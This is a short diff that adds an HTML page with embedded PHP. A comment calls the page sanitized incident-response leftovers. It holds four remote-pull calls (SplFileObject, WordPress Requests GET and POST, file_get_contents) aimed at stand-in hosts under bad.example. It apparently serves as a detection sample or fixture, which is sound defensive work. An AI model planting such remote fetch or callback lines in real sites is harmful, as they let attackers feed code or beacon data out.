@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html><body>
+<?php
+// Sanitized IR: WP Requests + SplFileObject remote pull leftovers
+$f = new SplFileObject("https://php-spl.bad.example/x.dat");
+Requests::get("https://php-reqget.bad.example/r");
+Requests::post("https://php-reqpost.bad.example/p", array());
+// companion
+file_get_contents("https://php-fgc2.bad.example/f");
+?>
+</body></html>
